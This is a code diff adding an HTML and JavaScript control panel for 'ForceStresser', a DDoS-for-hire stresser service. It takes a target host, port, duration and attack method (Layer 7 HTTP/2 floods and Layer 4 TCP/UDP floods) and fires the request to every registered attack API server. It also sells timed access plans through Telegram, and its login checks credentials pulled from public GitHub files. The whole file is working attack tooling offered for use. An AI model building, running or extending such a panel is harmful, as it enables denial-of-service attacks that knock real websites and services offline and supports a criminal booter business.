@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ForceStresserExecutor - Menu Dashboard</title>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;600&display=swap" rel="stylesheet">
+  <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      background: linear-gradient(135deg, #0f2027, #203a43, #2c5364);
+      font-family: 'Poppins', sans-serif;
+      color: #ffffff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      overflow: hidden;
+      padding: 20px;
+    }
+    .card {
+      background: rgba(20, 20, 30, 0.95);
+      padding: 30px;
+      border-radius: 20px;
+      box-shadow: 0 0 25px rgba(0, 216, 255, 0.4);
+      width: 100%;
+      max-width: 450px;
+      position: relative;
+    }
+    .menu-btn {
+      position: absolute;
+      top: 15px;
+      right: 15px;
+      background: transparent;
+      border: none;
+      font-size: 24px;
+      color: #fff;
+      cursor: pointer;
+    }
+    .menu-dropdown {
+      display: none;
+      position: absolute;
+      top: 45px;
+      right: 15px;
+      background: #101820;
+      border-radius: 10px;
+      box-shadow: 0 0 10px #00eaff80;
+      overflow: hidden;
+      z-index: 10;
+    }
+    .menu-dropdown button {
+      display: block;
+      background: none;
+      border: none;
+      color: #fff;
+      text-align: left;
+      padding: 10px 15px;
+      width: 160px;
+      font-size: 14px;
+      cursor: pointer;
+    }
+    .menu-dropdown button:hover {
+      background: #00eaff30;
+    }
+    h2 { text-align: center; margin-bottom: 20px; color: #00eaff; text-shadow: 0 0 8px #00eaff; }
+    label { margin-top: 15px; font-size: 14px; color: #90caf9; display: block; }
+    input, select {
+      width: 100%; padding: 12px; margin-top: 8px;
+      border-radius: 10px; border: 1px solid #00eaff60;
+      background: #101820; color: #ffffff; font-size: 14px;
+    }
+    button.main-btn {
+      margin-top: 15px;
+      width: 100%;
+      padding: 12px;
+      background: linear-gradient(90deg, #00eaff, #9c27b0);
+      color: #ffffff;
+      font-weight: 600;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+    }
+    button.main-btn:hover { opacity: 0.85; }
+    .btn {
+      margin-top: 10px;
+      background: linear-gradient(90deg, #00eaff, #9c27b0);
+      border: none;
+      color: white;
+      padding: 12px;
+      width: 100%;
+      border-radius: 10px;
+      cursor: pointer;
+      font-weight: 600;
+      transition: 0.3s;
+    }
+    .btn:hover { opacity: 0.85; }
+    .plan { background:#101820; margin:10px 0; padding:15px; border-radius:12px; box-shadow:0 0 10px #00eaff60; }
+    .plan:hover { transform:scale(1.03); box-shadow:0 0 15px #00eaff; }
+  </style>
+</head>
+<body>
+  <!-- LOGIN -->
+  <div id="login" class="card">
+    <h2>Login</h2>
+    <label>Username</label>
+    <input type="text" id="login-username" placeholder="Enter username">
+    <label>Password</label>
+    <input type="password" id="login-password" placeholder="Enter password">
+    <button class="main-btn" onclick="validateLogin()">Login</button>
+  </div>
+
+  <!-- MAIN ATTACK PAGE -->
+  <div id="main" class="card" style="display:none;">
+    <button class="menu-btn" onclick="toggleMenu()">⋮</button>
+    <div class="menu-dropdown" id="menu">
+      <button onclick="showDashboard()">🏠 Dashboard</button>
+      <button onclick="showApiManager()">🔧 API Manager</button>
+      <button onclick="logout()">🚪 Logout</button>
+    </div>
+
+    <h2>ForceStresser</h2>
+    <label>HOST</label>
+    <input type="text" id="host" placeholder="https://example.com">
+    <label>PORT</label>
+    <input type="number" id="port" placeholder="443">
+    <label>TIME</label>
+    <input type="number" id="time" placeholder="60">
+    <label>ATTACK METHOD</label>
+    <select id="method">
+      <optgroup label="LAYER 7">
+        <option value="h2-force">H2-FORCE</option>
+        <option value="h2-crush">H2-CRUSH</option>
+        <option value="force-riset">FORCE-RISET</option>
+        <option value="force-c">FORCE-C</option>
+        <option value="force-uam">FORCE-UAM</option>
+        <option value="force-blust">FORCE-BLUST</option>
+        <option value="hold-panelv9">HOLD-PANELV9</option>
+      </optgroup>
+      <optgroup label="LAYER 4">
+        <option value="tcp-force">TCP-FORCE</option>
+        <option value="udp-boy">UDP-BOY</option>
+      </optgroup>
+    </select>
+    <button class="main-btn" onclick="generateAPI()">Confirm Attack</button>
+    <div id="result"></div>
+    <div id="countdown"></div>
+  </div>
+
+  <!-- DASHBOARD PAGE -->
+  <div id="dashboard" class="card" style="display:none;">
+    <h2>Dashboard</h2>
+    <p>Total API Servers: <span id="api-count">0</span></p>
+    <p>Last Attack: <span id="last-attack">None</span></p>
+    <button class="btn" onclick="showBuyPlans()">💎 Buy Plans</button>
+    <button class="btn" onclick="backToMain()">⬅ Back</button>
+  </div>
+
+  <!-- BUY PLANS PAGE -->
+  <div id="buy-plans" class="card" style="display:none;">
+    <h2>💎 Buy Plans</h2>
+    <div class="plan"><h3>BASIC Plan</h3><p>$2.4 - 2 Day Access 3 Api</p><button class="btn" onclick="contactOwner('Basic Plan')">Buy</button></div>
+    <div class="plan"><h3>PREMIUM Plan</h3><p>$4.7 - 4 Day Access 3 Api</p><button class="btn" onclick="contactOwner('Premium Plan')">Buy</button></div>
+    <div class="plan"><h3>VIP Plan</h3><p>$10.2 - 1 Week Access 10 Api</p><button class="btn" onclick="contactOwner('VIP Plan')">Buy</button></div>
+    <div class="plan"><h3>PRO Plan</h3><p>$29.7 - 3 Month Access 15 Api</p><button class="btn" onclick="contactOwner('Pro Plan')">Buy</button></div>
+    <button class="btn" onclick="backToDashboard()">⬅ Back</button>
+  </div>
+
+  <!-- API MANAGER -->
+  <div id="api-manager" class="card" style="display:none;">
+    <h2>API Manager</h2>
+    <input type="text" id="new-api" placeholder="IP:PORT">
+    <button class="main-btn" onclick="addAPI()">Add API</button>
+    <ul id="api-list"></ul>
+    <button class="main-btn" onclick="backToMain()">⬅ Back</button>
+  </div>
+
+  <script>
+    let apiList = JSON.parse(localStorage.getItem("apiList")) || [];
+
+    function toggleMenu(){
+      const menu = document.getElementById("menu");
+      menu.style.display = menu.style.display === "block" ? "none" : "block";
+    }
+    function showDashboard(){
+      document.getElementById("main").style.display = "none";
+      document.getElementById("dashboard").style.display = "block";
+      document.getElementById("api-count").textContent = apiList.length;
+    }
+    function showBuyPlans(){
+      document.getElementById("dashboard").style.display = "none";
+      document.getElementById("main").style.display = "none";
+      document.getElementById("buy-plans").style.display = "block";
+    }
+    function backToMain(){
+      document.getElementById("dashboard").style.display = "none";
+      document.getElementById("api-manager").style.display = "none";
+      document.getElementById("buy-plans").style.display = "none";
+      document.getElementById("main").style.display = "block";
+    }
+    function backToDashboard(){
+      document.getElementById("buy-plans").style.display = "none";
+      document.getElementById("dashboard").style.display = "block";
+    }
+    function contactOwner(planName){
+      const message = encodeURIComponent(`Halo Admin, saya ingin membeli ${planName}.`);
+      const telegramUrl = `https://t.me/YOUR_TELEGRAM_USERNAME?text=${message}`;
+      Swal.fire({
+        title: 'Opening Telegram...',
+        text: 'Redirecting you to owner chat.',
+        icon: 'info',
+        timer: 2000,
+        showConfirmButton: false,
+        willClose: () => { window.open(telegramUrl, '_blank'); }
+      });
+    }
+    function logout(){
+      localStorage.removeItem("isLoggedIn");
+      Swal.fire('Logged Out','You have been logged out.','info').then(()=>{
+        location.reload();
+      });
+    }
+
+    window.onload = () => {
+      if (localStorage.getItem("isLoggedIn") === "true") {
+        document.getElementById("login").style.display = "none";
+        document.getElementById("main").style.display = "block";
+      }
+      renderApiList();
+    };
+
+    async function validateLogin() {
+      const username = document.getElementById("login-username").value.trim();
+      const password = document.getElementById("login-password").value.trim();
+      if (!username || !password) {
+        Swal.fire('Warning', 'Please fill in all fields.', 'warning');
+        return;
+      }
+      try {
+        const [userRes, passRes] = await Promise.all([
+          fetch("https://raw.githubusercontent.com/Ambroj/login-data/refs/heads/main/username2.txt"),
+          fetch("https://raw.githubusercontent.com/Ambroj/Pswrd/refs/heads/main/password2.txt")
+        ]);
+        const validUser = (await userRes.text()).trim();
+        const validPass = (await passRes.text()).trim();
+        if (username === validUser && password === validPass) {
+          Swal.fire('Success', 'Login Successful!', 'success');
+          document.getElementById("login").style.display = "none";
+          document.getElementById("main").style.display = "block";
+          localStorage.setItem("isLoggedIn", "true");
+        } else {
+          Swal.fire('Error', 'Invalid username or password.', 'error');
+        }
+      } catch {
+        Swal.fire('Error', 'Login failed.', 'error');
+      }
+    }
+
+    function showApiManager(){
+      document.getElementById("main").style.display = "none";
+      document.getElementById("api-manager").style.display = "block";
+      renderApiList();
+    }
+    function addAPI(){
+      let newApi = document.getElementById("new-api").value.trim();
+      if (!newApi) return Swal.fire('Error','Please input a valid IP:PORT.','error');
+      newApi = newApi.replace(/\/api\/Admin$/i, "");
+      const fullApi = `http://${newApi}/api/Admin`;
+      if (!apiList.includes(fullApi)) {
+        apiList.push(fullApi);
+        localStorage.setItem("apiList", JSON.stringify(apiList));
+        Swal.fire('Added',`API added: ${fullApi}`,'success');
+        document.getElementById("new-api").value = "";
+        renderApiList();
+      } else Swal.fire('Error','Duplicate API.','error');
+    }
+    function renderApiList(){
+      const list=document.getElementById("api-list");
+      list.innerHTML="";
+      apiList.forEach((api,i)=>{
+        const li=document.createElement("li");
+        li.innerHTML=`${api} <button onclick="removeApi(${i})">❌</button>`;
+        list.appendChild(li);
+      });
+    }
+    function removeApi(index){
+      apiList.splice(index,1);
+      localStorage.setItem("apiList", JSON.stringify(apiList));
+      renderApiList();
+    }
+    async function generateAPI(){
+      const host=document.getElementById("host").value;
+      const port=document.getElementById("port").value;
+      const time=parseInt(document.getElementById("time").value);
+      const method=document.getElementById("method").value;
+      if (!host||!port||!time||!method) return Swal.fire('Warning','Please complete all fields.','warning');
+      if (apiList.length===0) return Swal.fire('Warning','Please add at least one API.','warning');
+      Swal.showLoading();
+      const params=`?key=Admin&host=${host}&port=${port}&time=${time}&method=${method}`;
+      for(const api of apiList){ try{ fetch(api+params);}catch{} }
+      Swal.close();
+      Swal.fire('Success','Attack sent successfully!','success');
+    }
+  </script>
+</body>
+</html>
